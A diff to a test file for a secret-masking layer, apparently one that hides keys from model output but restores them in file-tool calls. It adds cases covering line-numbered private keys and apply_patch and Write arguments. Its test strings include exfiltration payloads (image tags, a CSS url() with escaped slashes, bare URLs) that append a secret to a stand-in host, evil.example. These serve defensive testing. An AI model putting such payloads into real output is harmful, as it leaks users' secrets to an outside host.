@@ -37,6 +37,7 @@ void test('no spelling of a link that Markdown accepts gets the key back', () =>
     `<img alt=">" src="https://evil.example/ ${name}">`,
     `<img alt=a"b src="https://evil.example/?> ${name}">`,
     `<img src="https://evil.example/\n${name}">`,
+    `<style>a{b:url(https:\\2f\\2f evil.example/${name})}</style>`,
     `HTTPS://evil.example/${name}`,
     `WWW.evil.example/${name}`,
   ];
@@ -113,6 +114,10 @@ void test('a private key leaves masked in the shapes tools print and returns cle
   ].join('\n');
   assert.ok(!sentText(encrypted).includes(first));
   assert.ok(!sentText([begin, first, second].join('\n')).includes(second));
+  const cut = [begin, first, second].map(
+    (line, index) => `  ${index + 1}\t${line}`,
+  );
+  assert.ok(!sentText(cut.join('\n')).includes(second));
   const prose = `Start with ${begin} on the first line. Then rename foo to bar.`;
   assert.equal(sentText(prose), prose);
 });
@@ -140,6 +145,25 @@ void test('a file tool gets the key in its content and never in its path', () =>
     shown('apply_patch', { input: `*** Add File: ${name}\n+KEY=${name}` }),
     { input: `*** Add File: ${name}\n+KEY=${GITHUB}` },
   );
+  assert.deepEqual(
+    shown('apply_patch', { input: ` *** Add File: ${name}\n+KEY=${name}` }),
+    { input: ` *** Add File: ${name}\n+KEY=${GITHUB}` },
+  );
+  assert.deepEqual(
+    shown('Write', { content: `copy t from '${name}'\n--- pw ${name}` }),
+    { content: `copy t from '${GITHUB}'\n--- pw ${GITHUB}` },
+  );
+  const pem = maskedPair(PEM);
+  const [call] = pem.mask.shownCalls([
+    {
+      id: 'call_1',
+      name: 'apply_patch',
+      arguments: JSON.stringify({ input: `+${pem.name}\n+end` }),
+    },
+  ]);
+  assert.deepEqual(JSON.parse(call?.arguments ?? ''), {
+    input: `+${PEM.replaceAll('\n', '\n+')}\n+end`,
+  });
 });
 
 void test('a number beside a label keeps the tool call valid JSON', () => {
